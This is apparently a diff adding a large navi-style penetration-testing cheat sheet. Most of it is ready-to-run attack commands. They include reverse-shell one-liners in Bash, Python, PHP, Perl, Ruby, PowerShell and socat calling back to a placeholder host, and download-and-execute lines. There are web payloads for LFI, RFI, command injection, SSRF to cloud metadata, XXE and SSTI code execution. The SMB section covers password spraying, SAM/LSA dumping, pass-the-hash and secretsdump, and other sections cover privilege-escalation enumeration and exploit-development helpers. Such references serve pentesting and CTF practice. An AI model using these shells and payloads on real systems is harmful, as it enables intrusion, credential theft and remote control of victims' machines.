+# List all payloads
+msfvenom -l payloads
+
+# List all encoders
+msfvenom -l encoders
+
+# List all formats
+msfvenom -l formats
+
+# List all platforms
+msfvenom -l platforms
+
+# Start multi/handler listener
+msfconsole -q -x "use exploit/multi/handler; set payload <payload>; set LHOST <lhost>; set LPORT <lport>; run"
+
+# Start handler for meterpreter
+msfconsole -q -x "use exploit/multi/handler; set payload windows/x64/meterpreter/reverse_tcp; set LHOST <lhost>; set LPORT <lport>; run"
+
+# Import nmap results to msf
+msfconsole -q -x "db_import <output_name>.xml; hosts; services; exit"
+
+# Pattern create (for buffer overflow)
+msf-pattern_create -l <pattern_length>
+
+# Pattern offset (find offset)
+msf-pattern_offset -q <pattern_value>
+
+# Generate cyclic pattern
+msf-pattern_create -l <pattern_length> -s <charset>
+
+$ module_type: echo -e "exploit\nauxiliary\npost\npayload\nencoder\nnop" --- --header "Module Type"
+$ platform: echo -e "windows\nlinux\nosx\nandroid\nphp\npython\njava" --- --header "Platform"
+$ module: echo "" --- --header "Module path (e.g. exploit/multi/handler)"
+$ cve_id: echo "" --- --header "CVE ID (e.g. 2021-44228)"
+$ lhost: ip -4 addr show | grep 'inet ' | grep -v '127.0.0.1' | awk '{print $2}' | cut -d/ -f1 | head -5 --- --header "Local IP"
+$ lport: echo -e "4444\n4443\n9001\n8888\n1337" --- --header "Local Port"
+$ payload: echo -e "linux/x64/meterpreter/reverse_tcp\nwindows/x64/meterpreter/reverse_tcp\nlinux/x64/shell_reverse_tcp\nwindows/x64/shell_reverse_tcp\nphp/meterpreter/reverse_tcp\njava/meterpreter/reverse_tcp" --- --header "Payload"
+$ encoder: echo -e "x86/shikata_ga_nai\nx64/xor\nx86/countdown\ncmd/powershell_base64" --- --header "Encoder"
+$ iterations: echo -e "1\n3\n5\n10" --- --header "Encoding Iterations"
+$ pattern_length: echo -e "500\n1000\n2000\n5000" --- --header "Pattern Length"
+
+% netcat, nc, reverse, shell, listener, connect
+
+# Listen on port (basic listener)
+nc -lvnp <lport>
+
+# Listen and save to file
+nc -lvnp <lport> > received_file
+
+# Connect to remote host
+nc <target> <port>
+
+# Send file to listener
+nc <target> <port> < <file>
+
+# Port scan with netcat
+nc -zv <target> <port_range>
+
+# Verbose port scan
+nc -zvw3 <target> <port_range>
+
+# Banner grabbing
+echo "" | nc -w3 <target> <port>
+
+# HTTP request via netcat
+echo -e "GET / HTTP/1.1\r\nHost: <target>\r\n\r\n" | nc <target> 80
+
+# Chat between two machines (listener)
+nc -lvnp <lport>
+
+# Bash reverse shell (one-liner)
+bash -i >& /dev/tcp/<lhost>/<lport> 0>&1
+
+# Python reverse shell
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("<lhost>",<lport>));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+
+# PHP reverse shell
+php -r '$sock=fsockopen("<lhost>",<lport>);exec("/bin/sh -i <&3 >&3 2>&3");'
+
+# Perl reverse shell
+perl -e 'use Socket;$i="<lhost>";$p=<lport>;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'
+
+# Ruby reverse shell
+ruby -rsocket -e'f=TCPSocket.open("<lhost>",<lport>).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
+
+# Socat reverse shell (encrypted)
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:<lhost>:<lport>
+
+# Socat listener (encrypted)
+socat -d -d TCP-LISTEN:<lport> STDOUT
+
+# Socat encrypted listener
+socat OPENSSL-LISTEN:<lport>,cert=cert.pem,verify=0 -
+
+# Socat encrypted reverse shell
+socat OPENSSL:<lhost>:<lport>,verify=0 EXEC:/bin/bash
+
+# Upgrade to fully interactive TTY (after getting shell)
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+
+# Fix terminal after upgrading shell (in background)
+stty raw -echo; fg
+
+# Set terminal rows and columns in shell
+export TERM=xterm && stty rows <rows> cols <cols>
+
+# PowerShell reverse shell
+powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('<lhost>',<lport>);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+
+# Create named pipe reverse shell
+mkfifo /tmp/f; nc <lhost> <lport> < /tmp/f | /bin/sh > /tmp/f 2>&1; rm /tmp/f
+
+$ port_range: echo -e "1-1024\n1-65535\n80-443\n20-25" --- --header "Port Range"
+$ rows: echo -e "40\n50\n60" --- --header "Terminal Rows"
+$ cols: echo -e "120\n160\n200" --- --header "Terminal Cols"
+
+% enum, enumeration, linux, privilege, escalation, privesc
+
+# Find SUID binaries
+find / -perm -4000 -type f 2>/dev/null
+
+# Find SGID binaries
+find / -perm -2000 -type f 2>/dev/null
+
+# Find SUID/SGID binaries
+find / -perm -u=s -o -perm -g=s -type f 2>/dev/null
+
+# Find world-writable files
+find / -writable -type f 2>/dev/null | grep -v proc
+
+# Find world-writable directories
+find / -writable -type d 2>/dev/null | grep -v proc
+
+# Find files with capabilities
+getcap -r / 2>/dev/null
+
+# Check sudo permissions
+sudo -l
+
+# Check crontab
+crontab -l 2>/dev/null; cat /etc/crontab 2>/dev/null; ls -la /etc/cron* 2>/dev/null
+
+# Check running services
+systemctl list-units --type=service --state=running
+
+# Check listening ports
+ss -tulnp
+
+# Check kernel version (for kernel exploits)
+uname -a
+
+# Check OS release
+cat /etc/os-release
+
+# Check writable /etc/passwd
+ls -la /etc/passwd /etc/shadow
+
+# List home directories
+ls -la /home/
+
+# Check for SSH keys
+find / -name "id_rsa" -o -name "id_ed25519" -o -name "authorized_keys" 2>/dev/null
+
+# Check environment variables
+env
+
+# Check PATH for writable dirs
+echo $PATH | tr ':' '\n' | xargs -I{} ls -ld {} 2>/dev/null | grep -w w
+
+# Find config files with passwords
+grep -rl "password\|passwd\|secret\|api.key\|token" /etc/ 2>/dev/null | head -20
+
+# Find readable .bash_history files
+find /home -name ".bash_history" -readable 2>/dev/null
+
+# Check for Docker socket
+ls -la /var/run/docker.sock 2>/dev/null
+
+# Check if in Docker container
+cat /proc/1/cgroup 2>/dev/null | grep -i docker
+
+# Check for LXC container
+cat /proc/1/environ 2>/dev/null | tr '\0' '\n' | grep -i container
+
+# Check NFS shares
+cat /etc/exports 2>/dev/null; showmount -e localhost 2>/dev/null
+
+# Check mounted drives
+mount | grep -v "proc\|sys\|cgroup"
+
+# Find recently modified files
+find / -mmin -10 -type f 2>/dev/null | grep -v proc
+
+# Check for backup files
+find / -name "*.bak" -o -name "*.old" -o -name "*.conf.orig" 2>/dev/null | head -20
+
+# Download and run LinPEAS
+curl -sL https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh
+
+# Download and run linux-exploit-suggester
+curl -sL https://raw.githubusercontent.com/mzet-/linux-exploit-suggester/master/linux-exploit-suggester.sh | sh
+
+# Check for pspy (process spy)
+find / -name "pspy*" 2>/dev/null
+
+# Enumerate network
+ip a; ip route; cat /etc/resolv.conf; arp -a
+
+% enum, enumeration, windows, privilege, escalation, privesc
+
+# Check current user privileges
+whoami /priv
+
+# Check current user groups
+whoami /groups
+
+# List all users
+net user
+
+# Show user details
+net user <username>
+
+# List groups
+net localgroup
+
+# Show group members
+net localgroup <group_name>
+
+# Check system info
+systeminfo
+
+# Check patches/hotfixes
+wmic qfe list
+
+# Check running services
+wmic service list brief
+
+# Check scheduled tasks
+schtasks /query /fo LIST /v
+
+# Check listening ports
+netstat -ano
+
+# Find unquoted service paths
+wmic service get name,displayname,pathname,startmode | findstr /i /v "C:\\Windows\\\\" | findstr /i /v '\"'
+
+# Check AlwaysInstallElevated
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated 2>nul
+
+# Check stored credentials
+cmdkey /list
+
+# Check PowerShell history
+type %APPDATA%\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+
+# Check for unattend.xml
+dir /s C:\unattend.xml C:\sysprep\unattend.xml 2>nul
+
+# Search for password in files
+findstr /si password *.txt *.ini *.config *.xml *.php
+
+# Check SAM and SYSTEM (if accessible)
+reg save HKLM\SAM sam.bak
+reg save HKLM\SYSTEM system.bak
+
+# Run winPEAS
+winpeas.exe
+
+# PowerShell: download and run
+powershell -ep bypass -c "IEX(New-Object Net.WebClient).DownloadString('http://<lhost>:<lport>/winpeas.ps1')"
+
+# Check for vulnerable drivers
+driverquery /v
+
+$ group_name: echo -e "Administrators\nRemote Desktop Users\nBackup Operators" --- --header "Group Name"
+
+% web, xss, lfi, rfi, rce, ssrf, injection, vulnerability
+
+# Test for LFI (Local File Inclusion)
+curl '<url>?<param>=../../../etc/passwd'
+
+# LFI with null byte (old PHP)
+curl '<url>?<param>=../../../etc/passwd%00'
+
+# LFI with double encoding
+curl '<url>?<param>=..%252f..%252f..%252fetc/passwd'
+
+# LFI with PHP filter (base64 source read)
+curl '<url>?<param>=php://filter/convert.base64-encode/resource=<remote_file>'
+
+# LFI log poisoning (check log access)
+curl '<url>?<param>=../../../var/log/apache2/access.log'
+
+# LFI PHP wrapper (data://)
+curl '<url>?<param>=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOz8+'
+
+# RFI (Remote File Inclusion)
+curl '<url>?<param>=http://<lhost>:<lport>/shell.php'
+
+# Test for command injection
+curl '<url>?<param>=;id'
+
+# Command injection with pipes
+curl '<url>?<param>=|whoami'
+
+# Command injection bypass (backticks)
+curl '<url>?<param>=`id`'
+
+# Command injection bypass ($())
+curl '<url>?<param>=$(id)'
+
+# Test for SSRF
+curl '<url>?<param>=http://127.0.0.1:<port>'
+
+# SSRF to cloud metadata (AWS)
+curl '<url>?<param>=http://169.254.169.254/latest/meta-data/'
+
+# SSRF to cloud metadata (GCP)
+curl '<url>?<param>=http://metadata.google.internal/computeMetadata/v1/'
+
+# Test for XXE (XML External Entity)
+curl -X POST <url> -H "Content-Type: application/xml" -d '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>'
+
+# Test for SSTI (Server-Side Template Injection)
+curl '<url>?<param>=\{\{7*7\}\}'
+
+# SSTI Jinja2 RCE
+curl '<url>?<param>=\{\{config.__class__.__init__.__globals__["os"].popen("id").read()\}\}'
+
+# XSS basic test
+curl '<url>?<param>=<script>alert(1)</script>'
+
+# XSS with img tag
+curl '<url>?<param>=<img src=x onerror=alert(1)>'
+
+# XSS with SVG
+curl '<url>?<param>=<svg/onload=alert(1)>'
+
+# Test for open redirect
+curl -v '<url>?<param>=https://evil.com'
+
+# Test CORS misconfiguration
+curl -H "Origin: https://evil.com" -v <url>
+
+# Check HTTP security headers
+curl -sI <url> | grep -iE 'x-frame|x-xss|x-content|strict-transport|content-security|referrer-policy'
+
+# Discover hidden parameters (arjun)
+arjun -u <url>
+
+# Check for directory listing
+curl -s <url>/ | grep -i "index of"
+
+% credentials, wordlist, generate, password
+
+# Generate wordlist with crunch
+crunch <min_len> <max_len> <characters> -o <output_name>.txt
+
+# Generate wordlist with pattern
+crunch <min_len> <max_len> -t <pattern> -o <output_name>.txt
+
+# Generate from charset (lowercase + digits)
+crunch <min_len> <max_len> abcdefghijklmnopqrstuvwxyz0123456789 -o <output_name>.txt
+
+# CeWL: generate wordlist from website
+cewl <url> -d <depth> -m <min_word_len> -w <output_name>.txt
+
+# CeWL: extract emails from website
+cewl <url> -d <depth> -e --email_file emails.txt
+
+# Generate wordlist from keywords (hashcat util)
+hashcat --stdout -r /usr/share/hashcat/rules/best64.rule <wordlist1> > <output_name>.txt
+
+# Sort and deduplicate wordlist
+sort -u <password_list> -o <output_name>.txt
+
+# Merge and deduplicate wordlists
+cat <wordlist1> <wordlist2> | sort -u > <output_name>.txt
+
+# Count entries in wordlist
+wc -l <password_list>
+
+# Filter wordlist by length
+awk 'length >= <min_len> && length <= <max_len>' <password_list> > <output_name>.txt
+
+# Generate username list from names
+cat names.txt | while read name; do echo "${name,,}"; echo "${name:0:1}${name##* }"; done | sort -u > users.txt
+
+$ min_len: echo -e "4\n6\n8" --- --header "Min Length"
+$ max_len: echo -e "8\n10\n12\n16" --- --header "Max Length"
+$ characters: echo -e "abcdefghijklmnopqrstuvwxyz\nabcdefghijklmnopqrstuvwxyz0123456789\nabcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789" --- --header "Character Set"
+$ pattern: echo -e "@@@@%%%%\nTest%%%%\n@@@@@@##" --- --header "Pattern (@=lower,#=upper,%=digit,^=special)"
+$ min_word_len: echo -e "5\n6\n8" --- --header "Min Word Length"
+
+% forensics, binwalk, strings, hex, steg, ctf
+
+# Extract strings from binary
+strings <file>
+
+# Extract strings (min length)
+strings -n <min_len> <file>
+
+# Extract wide (UTF-16) strings
+strings -el <file>
+
+# Extract and grep for interesting strings
+strings <file> | grep -iE 'password|secret|flag|key|token|admin|user'
+
+# Hex dump of file
+xxd <file> | head -50
+
+# Hex dump with offset
+xxd -s <offset> -l <length> <file>
+
+# Hex dump to plain hex
+xxd -p <file>
+
+# Reverse hex dump back to binary
+xxd -r -p <hex_file> <output_name>
+
+# Scan file for embedded files (binwalk)
+binwalk <file>
+
+# Extract embedded files
+binwalk -e <file>
+
+# Recursive extraction
+binwalk -eM <file>
+
+# Extract with dd (manual carving)
+dd if=<file> of=<output_name> bs=1 skip=<offset> count=<length>
+
+# Check file type / magic bytes
+file <file>
+
+# Show detailed file info
+file -k <file>
+
+# Show MIME type
+file --mime-type <file>
+
+# Show EXIF metadata
+exiftool <file>
+
+# Remove all metadata
+exiftool -all= <file>
+
+# Set custom metadata
+exiftool -Comment="<comment>" <file>
+
+# Steghide: hide data in image
+steghide embed -cf <cover_file> -ef <secret_file>
+
+# Steghide: extract hidden data
+steghide extract -sf <steg_file>
+
+# Steghide: extract with password
+steghide extract -sf <steg_file> -p '<password>'
+
+# Steghide: check if file has hidden data
+steghide info <steg_file>
+
+# zsteg: detect LSB steganography in PNG/BMP
+zsteg <file>
+
+# zsteg: all checks
+zsteg -a <file>
+
+# stegsolve alternative: check PNG bit planes
+identify -verbose <file>
+
+# Extract hidden zip from image
+foremost -i <file> -o <output_dir>
+
+# Recover deleted files (photorec)
+sudo photorec <device>
+
+# Recover with testdisk
+sudo testdisk <device>
+
+# Check for appended data after EOF
+binwalk -W <file>
+
+# Analyze PE file
+objdump -x <file>
+
+# Analyze ELF binary
+readelf -a <file>
+
+# Disassemble binary
+objdump -d <file> | head -100
+
+# Entropy analysis (detect encryption/compression)
+binwalk -E <file>
+
+# Compare two binaries
+diff <(xxd <file>) <(xxd <file2>)
+
+# Convert base64
+echo '<b64_string>' | base64 -d
+
+# Encode to base64
+echo -n '<plaintext>' | base64
+
+# ROT13 decode
+echo '<rot13_string>' | tr 'A-Za-z' 'N-ZA-Mn-za-m'
+
+# Decode URL encoding
+python3 -c "import urllib.parse; print(urllib.parse.unquote('<encoded_string>'))"
+
+# Decode hex string
+echo '<hex_string>' | xxd -r -p
+
+# CyberChef from CLI (if installed)
+# Use https://gchq.github.io/CyberChef/ in browser
+
+$ cover_file: find . -name "*.jpg" -o -name "*.png" -o -name "*.bmp" -o -name "*.wav" 2>/dev/null | head -20 --- --header "Cover File"
+$ secret_file: echo "" --- --header "File to hide"
+$ steg_file: find . -name "*.jpg" -o -name "*.png" -o -name "*.bmp" -o -name "*.wav" 2>/dev/null | head -20 --- --header "Steg File"
+$ b64_string: echo "" --- --header "Base64 String"
+$ rot13_string: echo "" --- --header "ROT13 String"
+$ encoded_string: echo "" --- --header "URL-encoded String"
+$ hex_string: echo "" --- --header "Hex String"
+$ offset: echo -e "0\n100\n256\n512\n1024" --- --header "Offset (bytes)"
+$ length: echo -e "100\n256\n512\n1024\n4096" --- --header "Length (bytes)"
+$ device: lsblk -dpno NAME | head -10 --- --header "Device"
+$ output_dir: echo -e "output\nextracted\nrecovered" --- --header "Output Directory"
+$ comment: echo "" --- --header "Comment"
+
+% gdb, debug, reverse, engineering, binary
+
+# Run binary in GDB
+gdb <binary>
+
+# Run binary with args in GDB
+gdb --args <binary> <args>
+
+# Run with GDB enhanced (pwndbg/gef/peda)
+gdb -q <binary>
+
+# Set breakpoint at function
+# (inside gdb) break <function_name>
+
+# Set breakpoint at address
+# (inside gdb) break *0x<address>
+
+# Run program
+# (inside gdb) run
+
+# Run with arguments
+# (inside gdb) run <args>
+
+# Step one instruction
+# (inside gdb) si
+
+# Step over function
+# (inside gdb) ni
+
+# Continue execution
+# (inside gdb) continue
+
+# Print register values
+# (inside gdb) info registers
+
+# Print specific register
+# (inside gdb) p $rax
+
+# Examine memory
+# (inside gdb) x/20x $rsp
+
+# Examine as string
+# (inside gdb) x/s 0x<address>
+
+# Examine as instructions
+# (inside gdb) x/10i $rip
+
+# Disassemble function
+# (inside gdb) disass <function_name>
+
+# Show backtrace
+# (inside gdb) bt
+
+# List functions
+# (inside gdb) info functions
+
+# Show sections
+# (inside gdb) info files
+
+# Set variable
+# (inside gdb) set $rax = 0x<value>
+
+# Generate core dump
+# (inside gdb) generate-core-file
+
+# Attach to running process
+gdb -p <pid>
+
+# Analyze core dump
+gdb <binary> <core_dump>
+
+# Run with GEF (GDB Enhanced Features)
+gdb -q -ex "source ~/.gdbinit-gef.py" <binary>
+
+# Check binary protections (checksec)
+checksec --file=<binary>
+
+# Check binary protections (pwntools)
+python3 -c "from pwn import *; print(ELF('<binary>').checksec())"
+
+# Decompile with Ghidra (headless)
+ghidra_headless /tmp ghidra_proj -import <binary> -postScript DecompileAll.java
+
+# Open in Ghidra GUI
+ghidra &
+
+# Disassemble with radare2
+r2 -A <binary>
+
+# Radare2: analyze and print functions
+r2 -qc 'aaa; afl' <binary>
+
+# Radare2: decompile function
+r2 -qc 'aaa; s main; pdg' <binary>
+
+# Radare2: show strings
+r2 -qc 'iz' <binary>
+
+# Check shared libraries
+ldd <binary>
+
+# Show symbols
+nm <binary>
+
+# Show dynamic symbols
+nm -D <binary>
+
+# Strip debugging symbols from binary
+strip <binary>
+
+# Find ROP gadgets (ROPgadget)
+ROPgadget --binary <binary>
+
+# Find ROP gadgets with specific instruction
+ROPgadget --binary <binary> | grep '<gadget_pattern>'
+
+# Find ROP gadgets (ropper)
+ropper --file <binary>
+
+# Find specific gadget
+ropper --file <binary> --search "<gadget_pattern>"
+
+# One gadget finder (libc exploits)
+one_gadget <libc_file>
+
+# Patch binary with patchelf
+patchelf --set-interpreter <interpreter> <binary>
+
+# Patch binary RPATH
+patchelf --set-rpath <rpath> <binary>
+
+$ binary: find . -type f -executable 2>/dev/null | head -20 --- --header "Binary"
+$ function_name: echo -e "main\n_start\ninit\nlogin\ncheck_password\nauth" --- --header "Function Name"
+$ address: echo "" --- --header "Memory Address (hex)"
+$ value: echo "" --- --header "Value (hex)"
+$ core_dump: find . -name "core*" 2>/dev/null | head -10 --- --header "Core Dump"
+$ gadget_pattern: echo -e "pop rdi\npop rsi\nret\nsyscall\nint 0x80\njmp rsp" --- --header "Gadget Pattern"
+$ libc_file: find / -name "libc.so*" 2>/dev/null | head -5 --- --header "Libc File"
+
+% pwntools, python, exploit, pwn, ctf
+
+# Pwntools: basic remote connection
+python3 -c "from pwn import *; r=remote('<target>',<port>); r.interactive()"
+
+# Pwntools: basic local process
+python3 -c "from pwn import *; p=process('./<binary>'); p.interactive()"
+
+# Pwntools: send payload
+python3 -c "from pwn import *; r=remote('<target>',<port>); r.sendline(b'<payload>'); print(r.recvall())"
+
+# Pwntools: generate cyclic pattern
+python3 -c "from pwn import *; print(cyclic(<pattern_length>))"
+
+# Pwntools: find cyclic offset
+python3 -c "from pwn import *; print(cyclic_find(b'<pattern_value>'))"
+
+# Pwntools: pack/unpack address (64-bit)
+python3 -c "from pwn import *; print(p64(0x<address>))"
+
+# Pwntools: pack address (32-bit)
+python3 -c "from pwn import *; print(p32(0x<address>))"
+
+# Pwntools: shellcraft (Linux x64 /bin/sh)
+python3 -c "from pwn import *; context.arch='amd64'; print(shellcraft.sh())"
+
+# Pwntools: assemble shellcode
+python3 -c "from pwn import *; context.arch='amd64'; print(asm(shellcraft.sh()).hex())"
+
+# Pwntools: generate format string payload
+python3 -c "from pwn import *; fmtstr=FmtStr(execute_fmt=lambda p: None); print(fmtstr_payload(<format_offset>, {0x<address>: 0x<value>}))"
+
+# Pwntools: check binary security
+python3 -c "from pwn import *; print(ELF('<binary>').checksec())"
+
+# Pwntools: find symbol address
+python3 -c "from pwn import *; e=ELF('<binary>'); print(hex(e.symbols['<function_name>']))"
+
+# Pwntools: find string in binary
+python3 -c "from pwn import *; e=ELF('<binary>'); print(hex(next(e.search(b'<search_term>'))))"
+
+# Pwntools: get GOT/PLT addresses
+python3 -c "from pwn import *; e=ELF('<binary>'); print('GOT:', {k:hex(v) for k,v in e.got.items()})"
+
+# Pwntools: find libc base
+python3 -c "from pwn import *; libc=ELF('<libc_file>'); print(hex(libc.symbols['system']))"
+
+# Install pwntools
+pip install pwntools
+
+$ format_offset: echo -e "6\n7\n8\n9\n10" --- --header "Format String Offset"
+
+% crypto, decode, encode, hash, cipher, ctf
+
+# MD5 hash
+echo -n '<plaintext>' | md5sum
+
+# SHA1 hash
+echo -n '<plaintext>' | sha1sum
+
+# SHA256 hash
+echo -n '<plaintext>' | sha256sum
+
+# SHA512 hash
+echo -n '<plaintext>' | sha512sum
+
+# File MD5
+md5sum <file>
+
+# File SHA256
+sha256sum <file>
+
+# Base64 encode
+echo -n '<plaintext>' | base64
+
+# Base64 decode
+echo '<b64_string>' | base64 -d
+
+# Base32 encode
+echo -n '<plaintext>' | base32
+
+# Base32 decode
+echo '<b32_string>' | base32 -d
+
+# Hex encode
+echo -n '<plaintext>' | xxd -p
+
+# Hex decode
+echo '<hex_string>' | xxd -r -p
+
+# URL encode
+python3 -c "import urllib.parse; print(urllib.parse.quote('<plaintext>'))"
+
+# URL decode
+python3 -c "import urllib.parse; print(urllib.parse.unquote('<encoded_string>'))"
+
+# ROT13
+echo '<plaintext>' | tr 'A-Za-z' 'N-ZA-Mn-za-m'
+
+# ROT47 (all printable ASCII)
+echo '<plaintext>' | tr '\!-~' 'P-~\!-O'
+
+# Caesar cipher brute force (all 26 shifts)
+for i in $(seq 0 25); do echo "ROT$i: $(echo '<plaintext>' | tr $(printf '%c-%c%c-%c' $((65+i)) $((90)) $((97+i)) $((122)))$(printf '%c-%c%c-%c' 65 $((64+i)) 97 $((96+i))) 'A-Za-z')"; done 2>/dev/null || python3 -c "s='<plaintext>'; [print(f'ROT{i}:', ''.join(chr((ord(c)-97+i)%26+97) if c.islower() else chr((ord(c)-65+i)%26+65) if c.isupper() else c for c in s)) for i in range(26)]"
+
+# XOR with key
+python3 -c "data=bytes.fromhex('<hex_string>'); key=b'<xor_key>'; print(bytes([d^key[i%len(key)] for i,d in enumerate(data)]))"
+
+# XOR single-byte brute force
+python3 -c "data=bytes.fromhex('<hex_string>'); [print(f'{k:02x}:', bytes([d^k for d in data])) for k in range(256) if all(32<=d^k<127 for d in data)]"
+
+# Vigenere brute force (use CyberChef for better results)
+python3 -c "from itertools import product; cipher='<plaintext>'; # Use CyberChef at gchq.github.io/CyberChef"
+
+# JWT decode (no verification)
+echo '<jwt_token>' | cut -d'.' -f2 | base64 -d 2>/dev/null; echo
+
+# JWT decode header
+echo '<jwt_token>' | cut -d'.' -f1 | base64 -d 2>/dev/null; echo
+
+# OpenSSL: generate RSA keypair
+openssl genrsa -out private.pem 2048
+
+# OpenSSL: extract public key
+openssl rsa -in private.pem -pubout -out public.pem
+
+# OpenSSL: encrypt with RSA public key
+openssl rsautl -encrypt -pubin -inkey public.pem -in <file> -out encrypted.bin
+
+# OpenSSL: decrypt with RSA private key
+openssl rsautl -decrypt -inkey private.pem -in encrypted.bin -out decrypted.txt
+
+# OpenSSL: encrypt file with AES
+openssl enc -aes-256-cbc -salt -in <file> -out encrypted.enc
+
+# OpenSSL: decrypt AES file
+openssl enc -d -aes-256-cbc -in encrypted.enc -out decrypted.txt
+
+# OpenSSL: view certificate info
+openssl x509 -in <cert_file> -text -noout
+
+# OpenSSL: check SSL/TLS of remote server
+openssl s_client -connect <target>:443
+
+# OpenSSL: check certificate expiry
+openssl s_client -connect <target>:443 2>/dev/null | openssl x509 -noout -dates
+
+# Python: RSA factorization (small primes)
+python3 -c "from sympy import factorint; n=<rsa_n>; print(factorint(n))"
+
+# Generate random password
+openssl rand -base64 <max_len>
+
+# Generate random hex string
+openssl rand -hex <max_len>
+
+$ b32_string: echo "" --- --header "Base32 String"
+$ xor_key: echo "" --- --header "XOR Key"
+$ jwt_token: echo "" --- --header "JWT Token"
+$ cert_file: find . -name "*.pem" -o -name "*.crt" -o -name "*.cer" 2>/dev/null | head -10 --- --header "Certificate File"
+$ rsa_n: echo "" --- --header "RSA modulus N"
+$ password: echo "" --- --header "Password"
+
+% smb, samba, enum, share, windows
+
+# List SMB shares (anonymous)
+smbclient -L //<target>/ -N
+
+# List SMB shares (authenticated)
+smbclient -L //<target>/ -U '<username>'
+
+# Connect to SMB share
+smbclient //<target>/<share_name> -U '<username>'
+
+# Connect anonymously
+smbclient //<target>/<share_name> -N
+
+# Download all files from share
+smbclient //<target>/<share_name> -U '<username>' -c 'recurse; prompt; mget *'
+
+# Upload file to share
+smbclient //<target>/<share_name> -U '<username>' -c 'put <file>'
+
+# Enum4linux: full SMB enumeration
+enum4linux -a <target>
+
+# Enum4linux: enumerate users
+enum4linux -U <target>
+
+# Enum4linux: enumerate shares
+enum4linux -S <target>
+
+# Enum4linux: enumerate groups
+enum4linux -G <target>
+
+# Enum4linux-ng (improved version)
+enum4linux-ng -A <target>
+
+# CrackMapExec: SMB enum
+crackmapexec smb <target>
+
+# CrackMapExec: list shares
+crackmapexec smb <target> -u '<username>' -p '<password>' --shares
+
+# CrackMapExec: password spray
+crackmapexec smb <target> -u <user_list> -p '<single_password>'
+
+# CrackMapExec: dump SAM
+crackmapexec smb <target> -u '<username>' -p '<password>' --sam
+
+# CrackMapExec: dump LSA
+crackmapexec smb <target> -u '<username>' -p '<password>' --lsa
+
+# CrackMapExec: pass the hash
+crackmapexec smb <target> -u '<username>' -H '<ntlm_hash>'
+
+# CrackMapExec: execute command
+crackmapexec smb <target> -u '<username>' -p '<password>' -x '<command>'
+
+# Mount SMB share
+sudo mount -t cifs //<target>/<share_name> /mnt -o user=<username>
+
+# Mount SMB share (anonymous)
+sudo mount -t cifs //<target>/<share_name> /mnt -o guest
+
+# Impacket: smbclient
+impacket-smbclient '<username>:<password>@<target>'
+
+# Impacket: psexec (get shell)
+impacket-psexec '<username>:<password>@<target>'
+
+# Impacket: wmiexec
+impacket-wmiexec '<username>:<password>@<target>'
+
+# Impacket: secretsdump
+impacket-secretsdump '<username>:<password>@<target>'
+
+# Impacket: pass the hash
+impacket-psexec -hashes ':<ntlm_hash>' '<username>@<target>'
+
+# rpcclient: null session
+rpcclient -U '' -N <target>
+
+# rpcclient: enumerate users
+rpcclient -U '' -N <target> -c 'enumdomusers'
+
+# rpcclient: enumerate groups
+rpcclient -U '' -N <target> -c 'enumdomgroups'
+
+# rpcclient: get user info
+rpcclient -U '' -N <target> -c 'queryuser <rid>'
+
+$ share_name: echo -e "C$\nADMIN$\nIPC$\nSHARES\nPublic" --- --header "Share Name"
+$ ntlm_hash: echo "" --- --header "NTLM Hash (LM:NT or just NT)"
+$ rid: echo -e "500\n501\n1000\n1001" --- --header "User RID"
+
+% dns, recon, subdomain, osint, enumeration
+
+# DNS lookup
+dig <domain>
+
+# DNS lookup (specific type)
+dig <domain> <dns_type>
+
+# DNS lookup (short answer)
+dig +short <domain>
+
+# Reverse DNS lookup
+dig -x <target>
+
+# DNS zone transfer attempt
+dig axfr @<dns_server> <domain>
+
+# DNS lookup all records
+dig any <domain>
+
+# Show full DNS trace
+dig +trace <domain>
+
+# nslookup
+nslookup <domain>
+
+# nslookup specific type
+nslookup -type=<dns_type> <domain>
+
+# whois lookup
+whois <domain>
+
+# Subdomain enumeration (subfinder)
+subfinder -d <domain>
+
+# Subdomain enum with all sources
+subfinder -d <domain> -all
+
+# Subdomain enum and save
+subfinder -d <domain> -o <output_name>.txt
+
+# Subdomain enum (amass passive)
+amass enum -passive -d <domain>
+
+# Subdomain enum (amass active)
+amass enum -active -d <domain>
+
+# Subdomain enum (amass brute force)
+amass enum -brute -d <domain> -w <dns_wordlist>
+
+# Subdomain takeover check
+subjack -w <output_name>.txt -t 100
+
+# Check alive subdomains (httpx)
+cat <output_name>.txt | httpx -silent
+
+# Check alive with status codes
+cat <output_name>.txt | httpx -silent -status-code -title
+
+# Screenshot discovered hosts
+cat <output_name>.txt | httpx -silent | gowitness file -f -
+
+# DNSRecon
+dnsrecon -d <domain>
+
+# DNSRecon zone transfer
+dnsrecon -d <domain> -t axfr
+
+# DNSRecon brute force subdomains
+dnsrecon -d <domain> -t brt -D <dns_wordlist>
+
+# Check DNS cache snooping
+dig +norecurse @<dns_server> <domain>
+
+# Find DNS servers for domain
+dig NS <domain> +short
+
+# Find mail servers
+dig MX <domain> +short
+
+# Find SPF record
+dig TXT <domain> +short | grep spf
+
+# Find DMARC record
+dig TXT _dmarc.<domain> +short
+
